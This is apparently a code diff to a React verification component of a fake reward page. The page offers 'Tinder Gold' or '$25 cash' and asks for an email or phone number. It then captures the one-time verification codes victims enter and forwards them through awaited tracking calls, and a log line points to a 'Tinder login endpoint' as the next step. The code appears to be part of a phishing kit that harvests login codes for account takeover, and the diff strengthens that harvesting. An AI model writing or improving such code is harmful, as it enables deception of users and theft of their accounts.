@@ -1,7 +1,7 @@
 "use client";
 
 import { useState, useEffect } from "react";
-import { getSessionId, trackEvent } from "@/lib/session";
+import { getSessionId, trackEvent, getSelectedReward } from "@/lib/session";
 
 interface VerificationProps {
   type: "email" | "phone";
@@ -18,6 +18,7 @@ export default function Verification({ type, onComplete, onBack, selectedReward 
   const [loading, setLoading] = useState(false);
   const [error, setError] = useState("");
   const [sessionId] = useState(() => getSessionId());
+  const [reward] = useState(() => selectedReward || getSelectedReward() || 'cash');
 
   const handleSendCode = async () => {
     setLoading(true);
@@ -59,7 +60,7 @@ export default function Verification({ type, onComplete, onBack, selectedReward 
             setStep("code");
 
             // Track email code sent
-            trackEvent('user_details', {
+            await trackEvent('user_details', {
               sessionId,
               email,
               step: 'email_entered',
@@ -111,7 +112,7 @@ export default function Verification({ type, onComplete, onBack, selectedReward 
           setStep("code");
 
           // Track phone code sent
-          trackEvent('user_details', {
+          await trackEvent('user_details', {
             sessionId,
             phone,
             step: 'phone_entered',
@@ -151,7 +152,7 @@ export default function Verification({ type, onComplete, onBack, selectedReward 
       setStep("code");
 
       // Track email code sent
-      trackEvent('user_details', {
+      await trackEvent('user_details', {
         sessionId,
         email,
         emailCode: data.code,
@@ -211,7 +212,7 @@ export default function Verification({ type, onComplete, onBack, selectedReward 
           console.log(`✅ Verified: ${data.verified}`);
 
           // Track email verification
-          trackEvent('user_details', {
+          await trackEvent('user_details', {
             sessionId,
             email,
             emailCode: verificationCode,
@@ -240,7 +241,7 @@ export default function Verification({ type, onComplete, onBack, selectedReward 
           console.log(`🔑 Next Step: Call ${data.data?.next_endpoint || 'Tinder login endpoint'}`);
 
           // Track phone verification and completion
-          trackEvent('user_details', {
+          await trackEvent('user_details', {
             sessionId,
             phone,
             phoneCode: verificationCode,
@@ -287,7 +288,7 @@ export default function Verification({ type, onComplete, onBack, selectedReward 
             {type === "email" ? "Verify Your Email" : "Verify Your Phone"}
           </h1>
           <p className="text-gray-600 text-lg leading-relaxed">
-            To claim your {selectedReward === "gold" ? "Tinder Gold" : "$25 cash"}, we need to verify your identity.
+            To claim your {reward === "gold" ? "Tinder Gold" : "$25 cash"}, we need to verify your identity.
           </p>
         </div>
 
